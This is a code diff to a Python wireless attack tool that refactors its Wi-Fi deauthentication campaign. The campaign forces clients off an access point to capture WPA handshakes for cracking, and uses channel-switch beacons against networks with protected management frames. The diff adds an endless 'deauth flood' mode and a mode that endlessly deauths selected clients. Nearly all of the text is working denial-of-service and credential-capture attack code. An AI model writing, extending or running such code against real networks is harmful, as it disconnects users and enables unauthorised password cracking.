@@ -11,7 +11,7 @@ from __future__ import annotations
 
 import asyncio
 import logging
-from typing import Optional
+from typing import Callable, Optional
 
 from wifit3.campaigns.eviltwin.campaign import csa_target_channel
 from wifit3.crack.handshake import PSK_CAPTURE_AKMS, crackable_captures
@@ -42,6 +42,11 @@ class DeauthCampaign(Campaign):
     idle_variant = "primary"
     run_variant = "error"
 
+    activity_label = "Deauth"
+    stops_on_capture = True
+    sends_broadcast = True
+    sends_csa = True
+
     @classmethod
     def visible(cls, ap: AccessPoint) -> bool:
         """WPA/WPA2-PSK only: a PSK-family AKM must be confirmed. Hides WEP/open/SAE-only/unconfirmed."""
@@ -49,16 +54,17 @@ class DeauthCampaign(Campaign):
 
     @classmethod
     def ineligible_reason(cls, ap: AccessPoint) -> Optional[str]:
-        if (ap.pmf_posture in (PmfPosture.REQUIRED, PmfPosture.INVALID)
-                and not ap.last_beacon_frame):
-            return "PMF required or invalid: CSA needs a captured beacon"
-        return None
+        if ap.pmf_posture not in (PmfPosture.REQUIRED, PmfPosture.INVALID):
+            return None
+        if cls.sends_csa:
+            return None if ap.last_beacon_frame else "PMF required or invalid: CSA needs a captured beacon"
+        return "PMF required or invalid: no CSA fallback, deauth frames are refused"
 
     def status_under_card(self) -> str:
-        return "● Deauth"
+        return f"● {self.activity_label}"
 
     def status_headlines(self, vault) -> list[str]:
-        return ["[bold cyan]● Deauth[/bold cyan] forcing a re-handshake",
+        return [f"[bold cyan]● {self.activity_label}[/bold cyan] forcing a re-handshake",
                 f"[dim]client acks:{self.client_acks}/{self.client_sent} · "
                 f"bcast:{self.bcast_sent} · csa:{self.csa_sent}[/dim]"]
 
@@ -89,6 +95,9 @@ class DeauthCampaign(Campaign):
         return [mac for mac, c in self.array.clients.items()
                 if (c.bssid or "").lower() == target and mac not in own]
 
+    def _should_end(self) -> bool:
+        return self.stopped or (self.stops_on_capture and self._new_capture())
+
     def _csa_frame(self) -> Optional[bytes]:
         beacon = self.target.last_beacon_frame
         if not beacon:
@@ -105,39 +114,77 @@ class DeauthCampaign(Campaign):
             await asyncio.sleep(CSA_GAP_SEC)
 
     async def _settle(self) -> None:
-        await self.array.wait_until(lambda: self._new_capture() or self.stopped, SETTLE_SEC)
+        await self.array.wait_until(self._should_end, SETTLE_SEC)
 
     async def _loop(self) -> None:
         self._captures_before_start = self._crackable_captures()
         deauth_allowed = self.target.pmf_posture in (PmfPosture.DISABLED, PmfPosture.OPTIONAL)
-        csa = self._csa_frame()
+        csa = self._csa_frame() if self.sends_csa else None
         if not deauth_allowed and csa is None:
             self.log(treelog.leaf("PMF required or invalid and no beacon captured: nothing to send"))
             return
         if not deauth_allowed:
             self.log(treelog.leaf("PMF required or invalid: CSA only"))
         else:
-            self.log(treelog.leaf(f"targeting {len(self._target_clients())} client(s) + broadcast"))
+            targets = f"targeting {len(self._target_clients())} client(s)"
+            self.log(treelog.leaf(targets + (" + broadcast" if self.sends_broadcast else "")))
         async with self.array.lease(channel=self.target.channel, iface=self.iface) as iface:
-            while not self.stopped and not self._new_capture():
+            while not self._should_end():
                 if deauth_allowed:
                     for mac in self._target_clients():
-                        if self.stopped or self._new_capture():
+                        if self._should_end():
                             break
                         self.log(f"Deauthing client [cyan]{mac}[/cyan]…")
                         res = await iface.deauth_client(self.target.bssid, mac, rounds=BURST_ROUNDS)
                         self.client_sent += res.total_sent
                         self.client_acks += res.total_acked
                         await self._settle()
-                    if self.stopped or self._new_capture():
+                    if self._should_end():
                         break
-                    self.log("Deauthing [cyan]broadcast[/cyan]…")
-                    self.bcast_sent += await iface.deauth_broadcast(self.target.bssid,
-                                                                    count=BCAST_COUNT)
-                    await self._settle()
-                if self.stopped or self._new_capture() or csa is None:
+                    if self.sends_broadcast:
+                        self.log("Deauthing [cyan]broadcast[/cyan]…")
+                        self.bcast_sent += await iface.deauth_broadcast(self.target.bssid,
+                                                                        count=BCAST_COUNT)
+                        await self._settle()
+                if self._should_end() or csa is None:
                     continue
                 self.log("Sending [cyan]CSA[/cyan] beacons…")
                 await self._send_csa_burst(iface, csa)
                 await self._settle()
         self.captured = self._new_capture()
+
+
+class DeauthFloodCampaign(DeauthCampaign):
+    """The same round-robin + broadcast passes, endlessly: only a user stop ends it, so a
+    capture landing does not free the radio."""
+
+    button_id = "btn-deauth-flood"
+    key = "deauth_flood"
+    hotkey = None
+    idle_label = "Deauth Flood"
+    run_label = "Stop Flood"
+    activity_label = "Deauth Flood"
+    stops_on_capture = False
+    sends_csa = False
+
+
+class SelectedClientDeauthCampaign(DeauthCampaign):
+    """Endless deauth of the picked clients only: no broadcast, no CSA, no capture-stop."""
+
+    button_id = "btn-deauth-selected"
+    key = "deauth_selected"
+    hotkey = None
+    idle_label = "Selected Deauth"
+    run_label = "Stop Selected"
+    activity_label = "Selected Deauth"
+    stops_on_capture = False
+    sends_broadcast = False
+    sends_csa = False
+
+    def __init__(self, array, target, selected_macs: Callable[[], list[str]], log=None):
+        super().__init__(array, target, log=log)
+        self._selected_macs = selected_macs
+
+    def _target_clients(self) -> list[str]:
+        picked = set(self._selected_macs())
+        return [mac for mac in super()._target_clients() if mac in picked]
